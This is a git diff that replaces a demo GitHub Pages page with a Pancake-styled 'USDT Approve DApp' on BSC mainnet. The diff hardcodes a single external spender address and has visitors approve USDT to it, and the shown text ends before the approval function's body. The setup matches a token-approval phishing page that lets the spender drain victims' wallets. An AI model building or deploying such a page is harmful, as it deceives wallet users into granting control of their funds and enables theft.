@@ -1,12 +1,64 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <title>My First GitHub Website</title>
+<meta charset="UTF-8">
+<title>USDT Approve DApp</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+
+<!-- Ensure ethers.js loads first -->
+<script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.min.js"></script>
+
+<style>
+/* Simple Pancake-style UI */
+body { margin:0; background:#f5f0ff; font-family:Arial; }
+.app { max-width:420px; margin:0 auto; padding:14px; }
+.card { background:#fff; border-radius:18px; padding:16px; box-shadow:0 8px 24px rgba(0,0,0,.08); }
+.top { display:flex; justify-content:space-between; align-items:center; margin-bottom:12px; }
+.btn { width:100%; padding:14px; border-radius:14px; border:none; font-size:16px; font-weight:600; cursor:pointer; }
+.connect { background:#1fc7d4; color:#fff; }
+.action { background:#7645d9; color:#fff; margin-top:10px; }
+input { width:100%; padding:14px; margin-top:10px; border-radius:14px; border:1px solid #ddd; font-size:16px; }
+.status { text-align:center; font-size:14px; margin-top:10px; color:#555; }
+</style>
 </head>
-<body style="font-family:Arial; text-align:center; padding:40px;">
-  <h1>Website Live Ho Gayi 🎉</h1>
-  <p>Agar aap ye page dekh rahe ho, to GitHub Pages sahi kaam kar raha hai.</p>
-  <p>Next step me hum sirf learning/demo cheezein add kar sakte hain.</p>
-</body>
-</html>
+
+<body>
+<div class="app">
+  <div class="top">
+    <h3>USDT Dashboard</h3>
+    <button class="btn connect" onclick="connectWallet()">Connect</button>
+  </div>
+
+  <div class="card">
+    <div class="token">
+      <strong>USDT</strong>
+      <span>BSC</span>
+    </div>
+    <input id="amount" type="number" placeholder="Enter USDT amount (e.g. 10)" />
+    <button class="btn action" onclick="approveUSDT()">Approve USDT</button>
+    <div class="status" id="status">Ready</div>
+  </div>
+</div>
+
+<script>
+/* ================= CONFIG ================ */
+const USDT_ADDRESS = "0x55d398326f99059fF775485246999027B3197955"; // USDT BEP20 on BSC
+const SPENDER_ADDRESS = "0x578b86B3d51fF707a3B4E1272eFfcD03979069e1"; // Your contract as spender
+const BSC_CHAIN_ID = "0x38"; // BSC Mainnet Chain ID
+
+/* USDT Approve ABI */
+const USDT_ABI = [{
+  "inputs": [
+    { "name": "spender", "type": "address" },
+    { "name": "amount", "type": "uint256" }
+  ],
+  "name": "approve",
+  "outputs": [{ "type": "bool" }],
+  "stateMutability": "nonpayable",
+  "type": "function"
+}];
+
+let provider = null;
+let signer = null;
+
+function setStatus(message)
